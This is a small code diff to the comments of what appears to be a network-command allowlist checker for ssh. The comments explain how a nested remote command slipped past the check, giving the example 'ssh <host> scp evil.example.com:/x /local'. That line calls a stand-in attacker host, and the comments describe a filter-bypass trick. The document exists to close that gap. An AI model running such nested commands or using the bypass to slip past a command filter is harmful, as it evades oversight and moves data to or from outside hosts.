@@ -300,8 +300,8 @@ def _net_ssh_hosts(seg: list, cmd: str, args: list) -> list:
     # 只解析出落点 nb（白名单）⇒ 整体豁免，实际先连了 evil。补 ProxyCommand 解析。
     hosts.extend(_net_proxy_hosts(seg))
     # 2026-11-12（D2）：ssh/rsh 的**其余位置参数是远端要执行的命令**，其中可能
-    # 再套一层 NET 命令：`ssh gem12 scp evil.example.com:/x /local` ⇒ 旧实现只看
-    # 落点 gem12（白名单）⇒ 整条豁免，实际先在 gem12 上执行了 scp 到外网。
+    # 再套一层 NET 命令：`ssh <生产主机> scp evil.example.com:/x /local` ⇒ 旧实现只看
+    # 落点 <生产主机>（白名单）⇒ 整条豁免，实际先在 <生产主机> 上执行了 scp 到外网。
     # 这里对远端命令串递归求值，把嵌套的 NET 目标一并纳入清单比对。
     # 2026-11-12（D2 补）取 seg 里**落点主机之后**的原始切片，不能拿
     # `args[1:]`：ssh 的 `-c`（cipher spec）在 _NET_OPTS_WITH_VALUE 里会被当
